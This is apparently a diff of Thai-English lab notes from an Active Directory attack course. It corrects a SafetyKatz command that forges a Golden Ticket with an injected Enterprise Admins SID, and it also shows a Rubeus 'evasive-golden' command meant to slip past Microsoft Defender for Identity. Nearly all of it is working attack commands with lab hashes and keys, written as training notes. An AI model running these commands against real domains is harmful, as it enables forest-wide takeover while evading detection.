@@ -41,7 +41,7 @@ Get-DomainGroupMember -Identity "Enterprise Admins" -Domain moneycorp.local
 ###  **Step 2**
 ```powershell
 # Step 2 - Forge Golden Ticket + ยัด EA SID เข้าไป
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "kerberos::golden user:Administrator domain:dollarcorp.moneycorp.local sid:S-1-5-21-719815819-3726368948-3917688648 sids:S-1-5-21-335606122-960912869-3279953914-519 krbtgt:4e9815869d2090ccfca61c1fe0d23986 ptt" "exit"
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-719815819-3726368948-3917688648 /sids:S-1-5-21-335606122-960912869-3279953914-519 /krbtgt:4e9815869d2090ccfca61c1fe0d23986 /ptt" "exit"
 
 # Step 2 (Stealth) - ใช้ Rubeus แอบเป็น DC แทน หลบ MDI
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-golden aes256:154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848 user:dcorp-dc$ id:1000 domain:dollarcorp.moneycorp.local sid:S-1-5-21-719815819-3726368948-3917688648 sids:S-1-5-21-335606122-960912869-3279953914-516,S-1-5-9 dc:DCORP-DC.dollarcorp.moneycorp.local ptt
